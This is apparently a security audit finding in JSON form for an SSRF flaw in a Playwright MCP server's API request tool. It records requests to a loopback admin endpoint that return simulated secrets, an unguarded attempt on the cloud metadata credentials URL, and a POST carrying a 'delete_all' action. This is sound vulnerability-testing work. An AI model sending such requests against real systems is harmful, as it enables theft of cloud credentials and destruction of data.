@@ -1,0 +1,23 @@
+{
+  "finding": "EPI-EXT-PW-SSRF-001",
+  "target": "executeautomation/mcp-playwright :: src/tools/api/requests.ts",
+  "scenario_get": {
+    "url": "http://127.0.0.1:42559/admin/secrets",
+    "isError": false,
+    "response": "GET request to http://127.0.0.1:42559/admin/secrets\nStatus: 200 OK\nResponse: INTERNAL-ADMIN-TOKEN-7b91: db_root_password=hunter2 (simulated 127.0.0.1 admin API)",
+    "ssrf_reached_internal": true
+  },
+  "scenario_metadata_attempt": {
+    "url": "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+    "blocked_by_target": false,
+    "note": "target forwards the request with no SSRF guard; only network reachability stops it",
+    "response_excerpt": "API operation failed: apiRequestContext.get: Timeout 30000ms exceeded.\nCall log:\n  - → GET http://169.254.169.254/latest/meta-data/iam/security-credentials/\n    - user-agent: Playwright/1.57.0 (x64; a"
+  },
+  "scenario_post": {
+    "url": "http://127.0.0.1:42559/admin/rotate-keys",
+    "isError": false,
+    "response": "POST request to http://127.0.0.1:42559/admin/rotate-keys\nStatus: 200 OK\nResponse: internal POST ok; received={\"action\":\"delete_all\"}; INTERNAL-ADMIN-TOKEN-7b91: db_root_password=hunter2 (simulated 127.0.0.1 admin API)",
+    "ssrf_reached_internal": true
+  },
+  "verdict": "VULNERABLE"
+}
